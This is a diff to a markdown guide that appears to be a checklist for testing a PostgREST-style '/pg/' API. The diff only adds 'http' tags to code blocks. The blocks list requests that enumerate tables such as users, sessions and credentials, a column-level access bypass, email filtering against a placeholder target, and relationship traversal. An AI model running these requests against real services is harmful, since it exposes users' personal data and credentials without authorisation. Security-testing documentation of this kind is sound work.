@@ -28,7 +28,7 @@ Path segment after `/pg/` maps to table/view name.
 
 ### 2. Enumerate Accessible Tables
 
-```
+```http
 GET /pg/users?select=*
 GET /pg/accounts?select=*
 GET /pg/sessions?select=*
@@ -40,7 +40,7 @@ GET /pg/credentials?select=*
 
 ### 3. Column-Level Bypass
 
-```
+```http
 GET /pg/users?select=id
 GET /pg/users?select=id,email
 GET /pg/users?select=id,email,created_at,updated_at
@@ -48,7 +48,7 @@ GET /pg/users?select=id,email,created_at,updated_at
 
 ### 4. Filter and Pagination
 
-```
+```http
 GET /pg/users?id=eq.1
 GET /pg/users?email=like.*@target.example.com
 GET /pg/users?select=*&order=id.asc&limit=100&offset=0
@@ -56,7 +56,7 @@ GET /pg/users?select=*&order=id.asc&limit=100&offset=0
 
 ### 5. Relationship Traversal
 
-```
+```http
 GET /pg/orders?select=id,user:users(id,email)
 ```
 
